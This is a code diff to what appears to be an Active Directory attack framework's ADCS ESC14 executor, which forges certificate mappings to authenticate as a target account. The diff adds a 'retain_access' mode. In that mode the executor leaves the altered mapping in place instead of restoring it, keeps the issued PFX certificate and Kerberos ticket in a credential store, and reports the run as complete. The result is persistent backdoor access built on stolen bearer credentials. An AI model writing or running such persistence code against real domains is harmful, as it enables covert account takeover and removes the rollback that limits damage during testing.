@@ -23,7 +23,7 @@ from ..recommend import ParamSpec, values
 from ._credential_common import _SnapshotPath
 from ._reveal_common import pkinit_hashes
 from .adcs_esc1 import _RE_AUTH_OK, _RE_CCACHE, _RE_REQ_ISSUED
-from .base import CAP_CCACHE, Credential, SecretReveal, StepRecord, ValidationExecutor, redact_argv
+from .base import CAP_CCACHE, CAP_PFX, Credential, SecretReveal, StepRecord, ValidationExecutor, redact_argv
 from .forge_common import _shred
 
 
@@ -68,6 +68,7 @@ class ADCSESC14Executor(ValidationExecutor):
     terminal_kind = "cert_issued_and_used"
     recovers_credentials = True
     mutating = True
+    retention_supported = True
     verified_recipe = True  # owned-lab CLI proof: ESC14 ticket -> target login -> DCSYNC
     pre = frozenset({states.S0_USER_CREDS})
     eff = frozenset({states.S_LOOTED_CREDS})
@@ -126,7 +127,11 @@ class ADCSESC14Executor(ValidationExecutor):
             "parse private certificate; require client-auth EKU, SKI, no UPN SAN",
             "temporarily set strong X509:<SKI> mapping; read back",
             f"certipy-ad auth -username {v['target_account']} followed by cache-backed SMB on {v['reauth_target']}",
-            "restore prior mappings and destroy issued bearer files; read back exact baseline",
+            (
+                "keep the proved mapping and privately store certificate/ticket material"
+                if ctx.config.retain_access
+                else "restore prior mappings and destroy issued bearer files; read back exact baseline"
+            ),
         ]
 
     @staticmethod
@@ -241,6 +246,31 @@ class ADCSESC14Executor(ValidationExecutor):
     def revealed_secrets(self, artifact):
         return list(artifact.get("_reveal", []))
 
+    def _retain_credentials(self, ctx, target, pfx_bytes, ccache_bytes):
+        """Persist both bearer forms before declaring the mapping retained."""
+        from ..credential_store import CredentialStore
+
+        if not pfx_bytes or not ccache_bytes:
+            raise ValueError("missing ESC14 bearer material")
+        principal = f"{_account(target)}@{ctx.config.domain}"
+        credentials = [
+            Credential(
+                state=states.cred_for(principal),
+                channel=channel,
+                value=_SnapshotPath(data, kind),
+                principal=principal,
+                domain=ctx.config.domain,
+                source_technique=self.technique,
+                secret_type=kind,
+                auth_usable=kind == "ccache",
+            )
+            for kind, channel, data in (
+                ("pfx", CAP_PFX, pfx_bytes),
+                ("ccache", CAP_CCACHE, ccache_bytes),
+            )
+        ]
+        CredentialStore.from_config(ctx.config).upsert(credentials)
+
     def execute(self, ctx, finding, params):
         cfg, v = ctx.config, values(params)
         target = v["target_account"]
@@ -268,6 +298,9 @@ class ADCSESC14Executor(ValidationExecutor):
         auth = self._auth(ctx)
         if auth is None:
             errors.append("missing_enrollment_auth")
+            return finish()
+        if cfg.retain_access and ctx.composed:
+            errors.append("retention_unsupported_in_composed_chain")
             return finish()
         baseline = self._read(ctx, target, auth, steps, "baseline_esc14_mapping")
         if baseline is None:
@@ -448,14 +481,44 @@ class ADCSESC14Executor(ValidationExecutor):
                                     pkinit_hashes(self.technique, target, output)
                                 )
                                 artifact["_ccache_bytes"] = cache.read_bytes()
+                                if cfg.retain_access:
+                                    artifact["_pfx_bytes"] = pfx.read_bytes()
             finally:
-                mutation["rollback"] = self.teardown(ctx, obligation, steps)
-                if mutation["rollback"]["verified"]:
+                retained = False
+                if cfg.retain_access and mapped and authenticated and reauthed:
+                    try:
+                        pfx_bytes = artifact.pop("_pfx_bytes")
+                        cache_bytes = artifact["_ccache_bytes"]
+                        _shred(folder)
+                        if any(path.is_file() for path in folder.glob("*.pfx")) or any(
+                            path.is_file() for path in folder.glob("*.ccache")
+                        ):
+                            raise OSError("temporary bearer material remains")
+                        self._retain_credentials(ctx, target, pfx_bytes, cache_bytes)
+                    except (KeyError, OSError, ValueError, TypeError):
+                        errors.append("retention_persistence_failed")
+                    else:
+                        retained = True
+                        mutation["retained"] = True
+                        mutation["rollback"] = {
+                            "performed": False,
+                            "verified": False,
+                            "method": "proved mapping intentionally retained",
+                        }
+                if not retained:
+                    mutation["rollback"] = self.teardown(ctx, obligation, steps)
+                if retained or mutation["rollback"]["verified"]:
                     ctx._pending_teardown = None
                 else:
                     errors.append("esc14_restore_unverified")
 
-        complete = bool(mapped and authenticated and reauthed and mutation["rollback"]["verified"])
+        complete = bool(
+            mapped and authenticated and reauthed
+            and (
+                mutation.get("retained")
+                or (mutation["rollback"]["verified"] and not cfg.retain_access)
+            )
+        )
         if not complete:
             artifact.pop("_ccache_bytes", None)
         artifact["terminal_fact"] = proof.build_terminal_fact(
@@ -464,7 +527,9 @@ class ADCSESC14Executor(ValidationExecutor):
             impersonated=f"{_account(target)}@{cfg.domain}",
             predicate=(
                 "issued a certificate, installed a strong explicit mapping, "
-                "authenticated as the mapped account, and restored the mapping"
+                "authenticated as the mapped account, and "
+                + ("retained the mapping by operator choice" if mutation.get("retained")
+                   else "restored the mapping")
             )
             if complete
             else "ESC14 explicit mapping authentication was not proved clean",
